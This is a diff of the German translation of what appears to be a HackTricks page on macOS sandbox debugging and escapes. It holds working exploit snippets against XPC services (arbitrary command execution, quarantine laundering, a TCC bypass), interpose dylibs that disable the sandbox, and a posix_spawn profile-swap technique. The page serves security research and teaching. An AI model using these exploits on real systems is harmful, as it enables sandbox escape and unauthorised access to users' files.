@@ -1,81 +1,81 @@
-# Debugging und Umgehung der macOS-Sandbox
+# <span class="translation-source-anchor" id="macos-sandbox-debug--bypass"></span>macOS-Sandbox: Debugging und Umgehung
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Sandbox-Ladevorgang
+## <span class="translation-source-anchor" id="sandbox-loading-process"></span>Ladevorgang der Sandbox
 
-<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Bild aus <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
+<figure><img src="../../../../../images/image (901).png" alt=""><figcaption><p>Bild von <a href="http://newosxbook.com/files/HITSB.pdf">http://newosxbook.com/files/HITSB.pdf</a></p></figcaption></figure>
 
-Im vorherigen Bild ist zu sehen, **wie die Sandbox geladen wird**, wenn eine Anwendung mit der Berechtigung **`com.apple.security.app-sandbox`** gestartet wird.
+Im vorherigen Bild ist zu sehen, **wie die Sandbox geladen wird** , wenn eine Anwendung mit der Berechtigung **`com.apple.security.app-sandbox`** gestartet wird.
 
 Der Compiler verknüpft `/usr/lib/libSystem.B.dylib` mit der Binärdatei.
 
-Dann ruft **`libSystem.B`** mehrere Funktionen auf, bis **`xpc_pipe_routine`** die Berechtigungen der Anwendung an **`securityd`** sendet. Securityd prüft, ob der Prozess in der Sandbox unter Quarantäne gestellt werden soll, und tut dies gegebenenfalls.\
-Schließlich wird die Sandbox mit einem Aufruf von **`__sandbox_ms`** aktiviert, der **`__mac_syscall`** aufruft.<sup>[[1]](#references)[[3]](#references)</sup>
+Anschließend ruft **`libSystem.B`** mehrere Funktionen auf, bis **`xpc_pipe_routine`** die Berechtigungen der Anwendung an **`securityd`** sendet. Securityd prüft, ob der Prozess in der Sandbox unter Quarantäne gestellt werden soll, und stellt ihn gegebenenfalls unter Quarantäne.\
+Schließlich wird die Sandbox durch einen Aufruf von **`__sandbox_ms`** aktiviert, der **`__mac_syscall`** aufruft.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Mögliche Umgehungen
+## <span class="translation-source-anchor" id="possible-bypasses"></span>Mögliche Umgehungen
 
-### Umgehung des Quarantäne-Attributs
+### <span class="translation-source-anchor" id="bypassing-quarantine-attribute"></span>Quarantäne-Attribut umgehen
 
-**Von Sandbox-Prozessen erstellte Dateien** erhalten das **Quarantäne-Attribut**, um Sandbox-Escapes zu verhindern: Wenn du eine neue Anwendung ablegst und zu starten versuchst, verhindert das Quarantäne-Flag den Start. Wenn du also **eine Datei oder einen Ordner *ohne* Quarantäne-Attribut ablegen kannst, kannst du aus der App Sandbox ausbrechen** — lege einfach ein `.app`-Bundle ab und starte es mit `open`, denn der neu gestartete Prozess läuft unter LaunchServices und nicht in deiner Sandbox.
+**Von sandboxgeschützten Prozessen erstellte Dateien** erhalten das **Quarantäne-Attribut** , um ein Entkommen aus der Sandbox zu verhindern: Wenn Sie eine neue Anwendung ablegen und versuchen, sie zu starten, hält das Quarantäne-Flag sie davon ab. Daher gilt: **Wenn Sie eine Datei oder einen Ordner *ohne* Quarantäne-Attribut ablegen können, können Sie der App Sandbox entkommen** – legen Sie einfach ein `.app`-Paket ab und starten Sie es mit `open`, denn der neu gestartete Prozess läuft unter LaunchServices und nicht in Ihrer Sandbox.
 
-Eine zuverlässige Methode, um eine **nicht unter Quarantäne gestellte Datei abzulegen**, ist, **einen anderen Prozess die Datei erstellen zu lassen**. Wie Mickey Jin in [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) dokumentiert, versieht die **App Sandbox** abgelegte Dateien mit Quarantäne, XPC-Dienste in der Service Sandbox hingegen nicht. Daher ließen sich mehrere nicht authentifizierte XPC-Dienste als Primitive zum „Quarantäne-Waschen“ nutzen:<sup>[[4]](#references)</sup>
+Eine zuverlässige Möglichkeit, eine **nicht unter Quarantäne stehende Datei ablegen** zu können, besteht darin, **einen anderen Prozess die Datei erstellen zu lassen**. Wie Mickey Jin in [**A New Era of macOS Sandbox Escapes**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) dokumentiert, versieht die **App Sandbox** abgelegte Dateien mit einem Quarantäne-Attribut, **XPC-Dienste, die in der Service Sandbox laufen, hingegen nicht**. Mehrere nicht authentifizierte XPC-Dienste ließen sich daher als Primitive zur „Quarantäne-Wäsche“ nutzen:<sup>[[4]](#references)</sup>
 
-- **CVE-2023-27944** (`TrialArchivingService`) und **CVE-2023-32414** (`ArchiveService`): extrahieren ein von einer Sandbox-App übergebenes Archiv an einen ausgewählten Speicherort, **ohne das Quarantäne-xattr auf den extrahierten Inhalt zu übertragen**.
-- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): Ein Path Traversal in `submitSignpostDataWithConfig:` ermöglichte das Erstellen **beliebiger Verzeichnisse ohne Quarantäne**, was ausreicht, um die vollständige Struktur eines `.app`-Bundles außerhalb des Containers aufzubauen.
-- **CVE-2024-27864** (`diskimagescontroller.xpc`): bindet ein unter Quarantäne gestelltes DMG ein, **ohne das resultierende Gerät unter Quarantäne zu stellen**, sodass die Apps auf dem eingebundenen Volume gestartet werden können.
+- **CVE-2023-27944** (`TrialArchivingService`) und **CVE-2023-32414** (`ArchiveService`): Sie entpacken ein von einer sandboxgeschützten App übergebenes Archiv an einem frei wählbaren Ort, **ohne das Quarantäne-xattr auf den entpackten Inhalt zu übertragen** .
+- **CVE-2023-42977** (`PerfPowerServicesSignpostReader`): Ein Path-Traversal-Fehler in `submitSignpostDataWithConfig:` ermöglichte das Erstellen **beliebiger Verzeichnisse ohne Quarantäne-Attribut** – genug, um außerhalb des Containers die vollständige Struktur eines `.app`-Pakets anzulegen.
+- **CVE-2024-27864** (`diskimagescontroller.xpc`): Bindet ein unter Quarantäne stehendes DMG ein, **ohne das resultierende Gerät unter Quarantäne zu stellen**, sodass sich die Apps auf dem eingebundenen Volume starten lassen.
 
 > [!TIP]
-> Beim Extrahieren **geht normalerweise das Ausführungsberechtigungs-Bit verloren**. Die bei CVE-2023-27944 verwendete Umgehung bestand darin, einen **Symlink** auf eine vorhandene signierte System-Binärdatei (z. B. `/System/Library/CoreServices/Automator Application Stub`) als Hauptprogramm des Bundles abzulegen. Dadurch bleibt es startbar, ohne dass eine abgelegte Datei `+x` benötigt.
+> Beim Entpacken wird üblicherweise **das Ausführungsberechtigungsbit entfernt**. Die bei CVE-2023-27944 verwendete Behelfslösung bestand darin, als Hauptprogramm des Pakets einen **symbolischen Link** zu einer vorhandenen signierten System-Binärdatei (z. B. `/System/Library/CoreServices/Automator Application Stub`) anzulegen, wodurch es sich starten lässt, ohne dass eine abgelegte Datei `+x` benötigt.
 
 > [!CAUTION]
-> Das funktioniert, weil die Prüfung durch das **Flag des zu startenden Elements** gesteuert wird: *„Wenn eine App oder anderer ausführbarer Code über den Finder oder die GUI gestartet wird, prüft macOS vor dem Laden das Quarantäne-Flag“*, und erst dann *„wird es Gatekeeper für die vollständigen Sicherheitsprüfungen beim ersten Start übergeben“* ([Erklärung: Quarantäne](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Kein Flag auf dem gestarteten Bundle bedeutet, dass Gatekeeper nicht greift — genau diese Möglichkeit bieten die oben genannten CVEs.<sup>[[5]](#references)</sup>
+> Der Grund, warum dies funktioniert, ist, dass die Prüfung durch das **Flag des gestarteten Objekts** bestimmt wird: *„Wenn eine App oder anderer ausführbarer Code über den Finder oder die grafische Oberfläche gestartet wird, prüft macOS vor dem Laden das Quarantäne-Flag“*, und erst danach *„wird es Gatekeeper für die vollständigen Sicherheitsprüfungen beim ersten Start übergeben“* ([Erklärung: Quarantäne](https://eclecticlight.co/2021/12/11/explainer-quarantine/)). Kein Flag für das gestartete Paket bedeutet keine Gatekeeper-Prüfung – genau diese Möglichkeit bieten die oben genannten CVEs.<sup>[[5]](#references)</sup>
 >
-> Beachte, dass du ein `.app`-Bundle auch missbrauchen könntest, wenn es bereits zum Ausführen autorisiert wurde (es hat ein Quarantäne-xattr mit gesetztem Flag „authorized to run“) ... allerdings kannst du jetzt nicht mehr in **`.app`**-Bundles schreiben, sofern du nicht über privilegierte TCC-Berechtigungen verfügst (die du innerhalb einer Sandbox nicht haben wirst).
+> Beachten Sie, dass Sie ein `.app`-Paket, das bereits zum Ausführen freigegeben wurde (es besitzt ein Quarantäne-xattr mit gesetztem Flag „zum Ausführen freigegeben“), ebenfalls missbrauchen könnten … außer, dass Sie nun nicht mehr in **`.app`** -Pakete schreiben können, sofern Sie keine privilegierten TCC-Berechtigungen haben (die Sie innerhalb einer Sandbox nicht haben werden).
 
-### Ausnutzen der Open-Funktionalität
+### <span class="translation-source-anchor" id="abusing-open-functionality"></span>Missbrauch der Open-Funktionalität
 
-In den [**letzten Beispielen zur Umgehung der Word-Sandbox**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv) ist zu sehen, wie sich die CLI-Funktionalität von **`open`** missbrauchen lässt, um die Sandbox zu umgehen.
+In den [**letzten Beispielen zur Umgehung der Word-Sandbox**](macos-office-sandbox-bypasses.md#word-sandbox-bypass-via-login-items-and-.zshenv) ist zu sehen, wie sich die **`open`** -CLI-Funktionalität missbrauchen lässt, um die Sandbox zu umgehen.
 
 
 {{#ref}}
 macos-office-sandbox-bypasses.md
 {{#endref}}
 
-### Launch Agents/Daemons
+### Launch-Agents/Daemons
 
-Auch wenn eine Anwendung **für den Betrieb in einer Sandbox vorgesehen ist** (`com.apple.security.app-sandbox`), lässt sich die Sandbox umgehen, indem sie beispielsweise **über einen LaunchAgent** (`~/Library/LaunchAgents`) ausgeführt wird.\
-Wie in [**diesem Beitrag**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818) erklärt, kannst du eine Sandbox-Anwendung automatisch als LaunchAgent ausführen lassen und möglicherweise über DyLib-Umgebungsvariablen schädlichen Code einschleusen, wenn du damit Persistenz erreichen möchtest.<sup>[[6]](#references)</sup>
+Selbst wenn eine Anwendung **für die Ausführung in einer Sandbox vorgesehen ist** (`com.apple.security.app-sandbox`), lässt sich die Sandbox umgehen, wenn sie beispielsweise **über einen LaunchAgent gestartet wird** (`~/Library/LaunchAgents`).\
+Wie in [**diesem Beitrag**](https://www.vicarius.io/vsociety/posts/cve-2023-26818-sandbox-macos-tcc-bypass-w-telegram-using-dylib-injection-part-2-3?q=CVE-2023-26818) erläutert, kannst du eine Anwendung, die in einer Sandbox ausgeführt wird, automatisch als LaunchAgent starten lassen, um Persistenz zu erreichen, und möglicherweise über DyLib-Umgebungsvariablen schädlichen Code einschleusen.<sup>[[6]](#references)</sup>
 
-### Missbrauch von Auto-Start-Speicherorten
+### <span class="translation-source-anchor" id="abusing-auto-start-locations"></span>Autostart-Orte missbrauchen
 
-Wenn ein Sandbox-Prozess **an einen Speicherort schreiben** kann, von dem aus **später eine nicht in einer Sandbox laufende Anwendung die Binärdatei ausführt**, kann er **ausbrechen, indem er die Binärdatei dort ablegt**. Gute Beispiele für solche Speicherorte sind `~/Library/LaunchAgents` und `/System/Library/LaunchDaemons`.
+Wenn ein Sandbox-Prozess an einen Ort **schreiben** kann, an dem **später eine Anwendung außerhalb der Sandbox die Binärdatei ausführt**, kann er die Sandbox verlassen, indem er die Binärdatei einfach dort **ablegt** . Gute Beispiele für solche Orte sind `~/Library/LaunchAgents` oder `/System/Library/LaunchDaemons`.
 
-Dafür können sogar **2 Schritte** nötig sein: Ein Prozess mit einer **weniger restriktiven Sandbox** (`file-read*`, `file-write*`) muss deinen Code ausführen, der dann an einen Speicherort schreibt, von dem aus er **ohne Sandbox ausgeführt wird**.
+Dazu können sogar **zwei Schritte** erforderlich sein: Ein Prozess mit einer **weniger restriktiven Sandbox** (`file-read*`, `file-write*`) führt deinen Code aus, der dann tatsächlich an einen Ort schreibt, an dem er **außerhalb der Sandbox ausgeführt wird**.
 
-Auf dieser Seite findest du weitere Informationen zu **Auto-Start-Speicherorten**:
+Auf dieser Seite findest du Informationen zu **Autostart-Orten**:
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-### Missbrauch anderer Prozesse
+### <span class="translation-source-anchor" id="abusing-other-processes"></span>Andere Prozesse missbrauchen
 
-Wenn du aus dem Sandbox-Prozess heraus **andere Prozesse kompromittieren** kannst, die in weniger restriktiven oder gar keinen Sandboxes laufen, kannst du aus deren Sandboxes ausbrechen:
+Wenn du von einem Sandbox-Prozess aus **andere Prozesse kompromittieren** kannst, die in weniger restriktiven Sandboxes (oder ohne Sandbox) ausgeführt werden, kannst du in deren Sandboxes ausbrechen:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/
 {{#endref}}
 
-### Verfügbare System- und Benutzer-Mach-Dienste
+### <span class="translation-source-anchor" id="available-system-and-user-mach-services"></span>Verfügbare Mach-Dienste für System und Benutzer
 
-Die Sandbox erlaubt außerdem die Kommunikation mit bestimmten **Mach-Diensten** über XPC, die im Profil `application.sb` definiert sind. Wenn du einen dieser Dienste **missbrauchen** kannst, kannst du möglicherweise **aus der Sandbox ausbrechen**.
+Die Sandbox erlaubt auch die Kommunikation mit bestimmten **Mach-Diensten** über XPC, die im Profil `application.sb` definiert sind. Wenn du einen dieser Dienste **missbrauchen** kannst, kannst du möglicherweise **die Sandbox verlassen**.
 
-Wie in [diesem Write-up](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) beschrieben, sind die Informationen zu Mach-Diensten in `/System/Library/xpc/launchd.plist` gespeichert. Alle System- und Benutzer-Mach-Dienste lassen sich finden, indem du diese Datei nach `<string>System</string>` und `<string>User</string>` durchsuchst.<sup>[[4]](#references)</sup>
+Wie in [dieser Analyse](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/) angegeben, sind die Informationen zu Mach-Diensten in `/System/Library/xpc/launchd.plist` gespeichert. Alle Mach-Dienste für System und Benutzer lassen sich finden, indem du in dieser Datei nach `<string>System</string>` und `<string>User</string>` suchst.<sup>[[4]](#references)</sup>
 
-Außerdem lässt sich mit `bootstrap_look_up` prüfen, ob ein Mach-Dienst für eine Sandbox-Anwendung verfügbar ist:
+Außerdem lässt sich prüfen, ob ein Mach-Dienst für eine Sandbox-Anwendung verfügbar ist, indem man `bootstrap_look_up` aufruft:
 
 ```objectivec
 void checkService(const char *serviceName) {
@@ -100,32 +100,32 @@ void print_available_xpc(void) {
 }
 ```
 
-### Verfügbare PID-Mach-Dienste
+### <span class="translation-source-anchor" id="available-pid-mach-services"></span>Verfügbare PID-Mach-Dienste
 
-Diese Mach-Dienste wurden erstmals missbraucht, um in [diesem Write-up aus der Sandbox auszubrechen](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Zu diesem Zeitpunkt waren **alle von einer Anwendung und ihrem Framework benötigten XPC-Dienste** in der PID-Domain der App sichtbar (dies sind Mach-Dienste mit `ServiceType` als `Application`).<sup>[[4]](#references)</sup>
+Diese Mach-Dienste wurden erstmals genutzt, um in [dieser Analyse aus der Sandbox auszubrechen](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Damals waren **alle XPC-Dienste, die von einer Anwendung und ihrem Framework benötigt wurden** , in der PID-Domäne der App sichtbar (dies sind Mach-Dienste mit `ServiceType` gleich `Application`).<sup>[[4]](#references)</sup>
 
-Um einen **XPC-Dienst einer PID-Domain zu kontaktieren**, muss er lediglich mit einer Zeile wie der folgenden in der App registriert werden:
+Um einen **XPC-Dienst in einer PID-Domäne zu kontaktieren**, muss er lediglich mit einer Zeile wie der folgenden in der App registriert werden:
 
 ```objectivec
 [[NSBundle bundleWithPath:@“/System/Library/PrivateFrameworks/ShoveService.framework"]load];
 ```
 
-Außerdem lassen sich alle **Application**-Mach-Services finden, indem man in `System/Library/xpc/launchd.plist` nach `<string>Application</string>` sucht.
+Außerdem lassen sich alle Mach-Dienste vom Typ **Application** finden, indem du in `System/Library/xpc/launchd.plist` nach `<string>Application</string>` suchst.
 
-Eine weitere Möglichkeit, gültige XPC-Services zu finden, ist, die Einträge hier zu überprüfen:
+Eine weitere Möglichkeit, gültige XPC-Dienste zu finden, besteht darin, die folgenden zu überprüfen:
 
 ```bash
 find /System/Library/Frameworks -name "*.xpc"
 find /System/Library/PrivateFrameworks -name "*.xpc"
 ```
 
-Mehrere Beispiele für den Missbrauch dieser Technik finden sich im [**Originalbeitrag**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Die folgenden Beispiele sind jedoch zusammengefasst.<sup>[[4]](#references)</sup>
+Mehrere Beispiele für den Missbrauch dieser Technik findest du in der [**ursprünglichen Analyse**](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/). Im Folgenden sind einige zusammengefasste Beispiele aufgeführt.<sup>[[4]](#references)</sup>
 
 #### /System/Library/PrivateFrameworks/StorageKit.framework/XPCServices/storagekitfsrunner.xpc
 
-Dieser Dienst lässt alle XPC-Verbindungen zu, indem er stets `YES` zurückgibt. Die Methode `runTask:arguments:withReply:` führt einen beliebigen Befehl mit beliebigen Parametern aus.
+Dieser Dienst lässt jede XPC-Verbindung zu, indem er stets `YES` zurückgibt, und die Methode `runTask:arguments:withReply:` führt einen beliebigen Befehl mit beliebigen Parametern aus.
 
-Der exploit war „so einfach wie“:
+Der Exploit war „so einfach wie folgt“:
 
 ```objectivec
 @protocol SKRemoteTaskRunnerProtocol
@@ -148,11 +148,11 @@ void exploit_storagekitfsrunner(void) {
 
 #### /System/Library/PrivateFrameworks/AudioAnalyticsInternal.framework/XPCServices/AudioAnalyticsHelperService.xpc
 
-Dieser XPC-Dienst erlaubte jedem Client den Zugriff, indem er immer `YES` zurückgab. Die Methode `createZipAtPath:hourThreshold:withReply:` akzeptierte den Pfad zu einem Ordner und komprimierte ihn in eine ZIP-Datei.
+Dieser XPC-Dienst ließ jeden Client zu, indem er stets `YES` zurückgab, und die Methode `createZipAtPath:hourThreshold:withReply:` nahm den Pfad zu einem Ordner entgegen und komprimierte ihn in eine ZIP-Datei.
 
-Daher ist es möglich, eine gefälschte App-Ordnerstruktur zu erstellen, sie zu komprimieren und anschließend zu entpacken und auszuführen, um der Sandbox zu entkommen, da die neuen Dateien nicht das Quarantäneattribut haben.
+Daher ist es möglich, eine gefälschte App-Ordnerstruktur zu erstellen, sie zu komprimieren und anschließend zu entpacken und auszuführen, um die Sandbox zu verlassen, da die neuen Dateien nicht das Quarantäneattribut haben.
 
-Der Exploit sah so aus:
+Der Exploit war:
 
 ```objectivec
 @protocol AudioAnalyticsHelperServiceProtocol
@@ -193,9 +193,9 @@ void exploit_AudioAnalyticsHelperService(void) {
 
 #### /System/Library/PrivateFrameworks/WorkflowKit.framework/XPCServices/ShortcutsFileAccessHelper.xpc
 
-Dieser XPC-Dienst kann dem XPC-Client über die Methode `extendAccessToURL:completion:` Lese- und Schreibzugriff auf eine beliebige URL gewähren. Die Methode akzeptierte jede Verbindung. Da der XPC-Dienst über FDA verfügt, lassen sich diese Berechtigungen missbrauchen, um TCC vollständig zu umgehen.
+Dieser XPC-Dienst ermöglicht es, dem XPC-Client über die Methode `extendAccessToURL:completion:`, die jede Verbindung akzeptierte, Lese- und Schreibzugriff auf eine beliebige URL zu gewähren. Da der XPC-Dienst über FDA verfügt, lassen sich diese Berechtigungen missbrauchen, um TCC vollständig zu umgehen.
 
-Der Exploit sah folgendermaßen aus:
+Der Exploit war:
 
 ```objectivec
 @protocol WFFileAccessHelperProtocol
@@ -225,25 +225,25 @@ void expoit_ShortcutsFileAccessHelper(NSString *target) {
 }
 ```
 
-### Statisches Kompilieren & dynamisches Linken
+### <span class="translation-source-anchor" id="static-compiling--dynamically-linking"></span>Statische Kompilierung und dynamische Verknüpfung
 
-[**Diese Forschung**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) entdeckte 2 Wege, die Sandbox zu umgehen. Denn die Sandbox wird im Userland angewendet, sobald die **libSystem**-Bibliothek geladen wird. Wenn ein Binary vermeiden könnte, sie zu laden, würde es nie in eine Sandbox eingeschlossen werden:<sup>[[2]](#references)</sup>
+[**Diese Forschung**](https://saagarjha.com/blog/2020/05/20/mac-app-store-sandbox-escape/) entdeckte zwei Möglichkeiten, die Sandbox zu umgehen. Die Sandbox wird im Userspace angewendet, wenn die Bibliothek **libSystem** geladen wird. Könnte eine Binärdatei deren Laden vermeiden, würde sie nie in eine Sandbox eingeschlossen werden:<sup>[[2]](#references)</sup>
 
-- Wenn das Binary **vollständig statisch kompiliert** wäre, könnte es vermeiden, diese Bibliothek zu laden.
-- Wenn das **Binary keine Bibliotheken laden müsste** (weil sich der Linker ebenfalls in libSystem befindet), müsste es libSystem nicht laden.
+- Wäre die Binärdatei **vollständig statisch kompiliert**, könnte sie das Laden dieser Bibliothek vermeiden.
+- Wenn die **Binärdatei keine Bibliotheken laden müsste** (weil sich der Linker ebenfalls in libSystem befindet), müsste sie libSystem nicht laden.
 
 ### Shellcodes
 
-Beachte, dass **sogar Shellcodes** auf ARM64 mit `libSystem.dylib` gelinkt werden müssen:
+Beachten Sie, dass **sogar Shellcodes** unter ARM64 mit `libSystem.dylib` verknüpft werden müssen:
 
 ```bash
 ld -o shell shell.o -macosx_version_min 13.0
 ld: dynamic executables or dylibs must link with libSystem.dylib for architecture arm64
 ```
 
-### Nicht vererbte Einschränkungen
+### <span class="translation-source-anchor" id="not-inherited-restrictions"></span>Nicht vererbte Einschränkungen
 
-Wie im **[Bonus dieses Write-ups](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** erklärt, kann eine Sandbox-Einschränkung wie folgt aussehen:<sup>[[4]](#references)</sup>
+Wie im **[Bonus dieses Artikels](https://jhftss.github.io/A-New-Era-of-macOS-Sandbox-Escapes/)** erläutert, lässt sich eine Sandbox-Einschränkung wie diese:<sup>[[4]](#references)</sup>
 
 ```
 (version 1)
@@ -251,7 +251,7 @@ Wie im **[Bonus dieses Write-ups](https://jhftss.github.io/A-New-Era-of-macOS-Sa
 (deny file-write* (literal "/private/tmp/sbx"))
 ```
 
-kann umgangen werden, indem beispielsweise ein neuer Prozess ausgeführt wird:
+umgehen, indem ein neuer Prozess beispielsweise Folgendes ausführt:
 
 ```bash
 mkdir -p /tmp/poc.app/Contents/MacOS
@@ -260,13 +260,13 @@ chmod +x /tmp/poc.app/Contents/MacOS/poc
 open /tmp/poc.app
 ```
 
-Allerdings erbt dieser neue Prozess natürlich keine Entitlements oder Privilegien vom übergeordneten Prozess.
+Dieser neue Prozess übernimmt jedoch natürlich keine Berechtigungen oder Privilegien vom übergeordneten Prozess.
 
-### Eine geerbte Sandbox mit Spawn-Attributen ersetzen (ältere macOS-Versionen)
+### <span class="translation-source-anchor" id="replacing-an-inherited-sandbox-with-spawn-attributes-older-macos"></span>Eine geerbte Sandbox mit Spawn-Attributen ersetzen (ältere macOS-Versionen)
 
-Ein normaler `posix_spawn()`-Kindprozess erbt die Sandbox seines übergeordneten Prozesses. Bei macOS-Builds vor dem Fix vom Februar 2026 konnte ein sandboxed übergeordneter Prozess stattdessen über `posix_spawnattr_setmacpolicyinfo_np()` einen **Namen eines integrierten Profils** an die `Sandbox`-MAC-Policy übergeben. Der Kindprozess erhielt dann dieses Profil *anstelle* der Einschränkungen des übergeordneten Prozesses. Das integrierte Profil `no-network` erlaubte weiterhin den Zugriff auf das Home-Verzeichnis des Benutzers, sodass ein Kindprozess wie `/bin/bash` auf Dateien zugreifen konnte, die dem App-Sandbox-übergeordneten Prozess nicht zugänglich waren. Dies unterscheidet sich vom [LaunchServices `open` route](#not-inherited-restrictions), bei dem ein separater Dienst den Prozess startet. Eine Beschreibung des allgemeinen Eingabepfads findest du unter [MACF policy-specific spawn attributes](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input).<sup>[[7]](#references)</sup>
+Ein normaler `posix_spawn()`-Kindprozess erbt die Sandbox seines übergeordneten Prozesses. Bei macOS-Builds vor der Fehlerbehebung vom Februar 2026 konnte ein Sandbox-geschützter übergeordneter Prozess stattdessen einen **integrierten Profilnamen** an die MAC-Richtlinie `Sandbox` über `posix_spawnattr_setmacpolicyinfo_np()` übergeben. Der Kindprozess erhielt dann dieses Profil *anstelle* der Einschränkungen des übergeordneten Prozesses. Das integrierte Profil `no-network` erlaubte weiterhin den Zugriff auf das Home-Verzeichnis des Benutzers, sodass ein Kindprozess wie `/bin/bash` auf Dateien zugreifen konnte, auf die der übergeordnete App-Sandbox-Prozess keinen Zugriff hatte. Dies unterscheidet sich vom [LaunchServices-`open`-Weg](#not-inherited-restrictions), bei dem ein separater Dienst den Prozess startet. Unter [MACF-richtlinienspezifische Spawn-Attribute](../../macos-macf-mandatory-access-control-framework.md#policy-specific-spawn-attributes-as-a-macf-input) finden Sie den allgemeinen Eingabepfad.<sup>[[7]](#references)</sup>
 
-Um die Grenze auf einem **betroffenen, isolierten macOS-Host** zu testen, erstelle ein harmloses Canary im Home-Verzeichnis außerhalb des App-Containers. Starte denselben Kindprozess zunächst von einem bereits sandboxed übergeordneten Prozess aus mit normalem `posix_spawn()` und dann mit einem Sandbox-Spawn-Attribut-Blob, der `no-network` auswählt; vergleiche, ob der Kindprozess das Canary lesen kann. Das folgende Fragment verwendet die private Definition von `sandbox_spawnattr_t` und die Funktionsdeklarationen aus Siguza's [sample launcher](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec). Ergänze bei der Integration in eine Test-App eine normale Fehlerbehandlung.<sup>[[7]](#references)[[8]](#references)</sup>
+Um die Grenze auf einem **betroffenen, isolierten macOS-Host** zu testen, erstellen Sie im Benutzerverzeichnis außerhalb des App-Containers eine harmlose Canary-Datei. Führen Sie dasselbe Kind zunächst von einem bereits sandboxed übergeordneten Prozess mit gewöhnlichem `posix_spawn()` und anschließend mit einem Sandbox-Spawn-Attribut-Blob aus, der `no-network` auswählt; vergleichen Sie, ob das Kind die Canary-Datei lesen kann. Das folgende Fragment verwendet die private Definition `sandbox_spawnattr_t` und die Funktionsdeklarationen aus Siguza's [Beispiel-Launcher](https://gist.github.com/Siguza/e9e6e2387b11ee5aec1b1c27c60d43ec). Fügen Sie bei der Integration in eine Test-App eine reguläre Fehlerbehandlung hinzu.<sup>[[7]](#references)[[8]](#references)</sup>
 
 ```c
 sandbox_spawnattr_t sb;
@@ -281,11 +281,11 @@ int err = posix_spawn(&pid, "/bin/bash", NULL, &attr, argv, environ);
 if (!err) waitpid(pid, NULL, 0);
 ```
 
-Ein erfolgreicher Rückgabewert von `posix_spawn()` ist kein Beweis für einen Escape: Prüfen Sie den **effektiven Dateizugriff des Kindes** anhand der Baseline für gewöhnliche Kindprozesse. Gepatchte Systeme lehnen ein integriertes Profil ab, das von einem bereits sandboxed Aufrufer angefordert wird, sofern dieser nicht über das private Entitlement `com.apple.private.security.sandbox-spawnattrs` verfügt. Betrachten Sie dieses historische Verhalten nicht als aktuellen Bypass.<sup>[[7]](#references)</sup>
+Ein erfolgreicher Rückgabewert von `posix_spawn()` beweist keinen Ausbruch: Prüfen Sie den **effektiven Dateizugriff des Kindes** im Vergleich zum normalen Ausgangswert eines Kindes. Gepatchte Systeme lehnen ein angefordertes integriertes Profil von einem bereits sandboxed Aufrufer ab, sofern dieser nicht über das private Entitlement `com.apple.private.security.sandbox-spawnattrs` verfügt. Betrachten Sie dieses historische Verhalten nicht als aktuellen Bypass.<sup>[[7]](#references)</sup>
 
-### Entitlements
+### <span class="translation-source-anchor" id="entitlements"></span>Berechtigungen
 
-Beachten Sie, dass manche **Aktionen** von der **Sandbox erlaubt** werden können, wenn eine Anwendung ein bestimmtes **Entitlement** besitzt, wie hier:
+Beachten Sie, dass manche **Aktionen** möglicherweise **von der Sandbox erlaubt** werden, wenn eine Anwendung über ein bestimmtes **Entitlement** verfügt, wie etwa in:
 
 ```scheme
 (when (entitlement "com.apple.security.network.client")
@@ -297,16 +297,16 @@ Beachten Sie, dass manche **Aktionen** von der **Sandbox erlaubt** werden könne
              [...]
 ```
 
-### Interposting Bypass
+### Interposting-Bypass
 
-Weitere Informationen zu **Interposting** findest du hier:
+Weitere Informationen zu **Interposting** finden Sie unter:
 
 
 {{#ref}}
 ../../../macos-proces-abuse/macos-function-hooking.md
 {{#endref}}
 
-#### Interpost `_libsecinit_initializer`, um die Sandbox zu verhindern
+#### <span class="translation-source-anchor" id="interpost-_libsecinit_initializer-to-prevent-the-sandbox"></span>Schalte `_libsecinit_initializer` dazwischen, um die Sandbox zu umgehen
 
 ```c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -332,7 +332,7 @@ _libsecinit_initializer called
 Sandbox Bypassed!
 ```
 
-#### Interpost `__mac_syscall`, um die Sandbox zu umgehen
+#### <span class="translation-source-anchor" id="interpost-__mac_syscall-to-prevent-the-sandbox"></span>`__mac_syscall` per Interposting einschleusen, um die Sandbox zu umgehen
 
 ```c:interpose.c
 // gcc -dynamiclib interpose.c -o interpose.dylib
@@ -378,7 +378,7 @@ __mac_syscall invoked. Policy: Sandbox, Call: 4
 Sandbox Bypassed!
 ```
 
-### Debug & bypass Sandbox mit lldb
+### <span class="translation-source-anchor" id="debug--bypass-sandbox-with-lldb"></span>Sandbox mit lldb debuggen und umgehen
 
 Kompilieren wir eine Anwendung, die sandboxed sein sollte:
 
@@ -423,7 +423,7 @@ int main() {
 {{#endtab}}
 {{#endtabs}}
 
-Kompiliere dann die App:
+Kompilieren Sie dann die App:
 
 ```bash
 # Compile it
@@ -436,8 +436,8 @@ codesign -s <cert-name> --entitlements entitlements.xml sand
 ```
 
 > [!CAUTION]
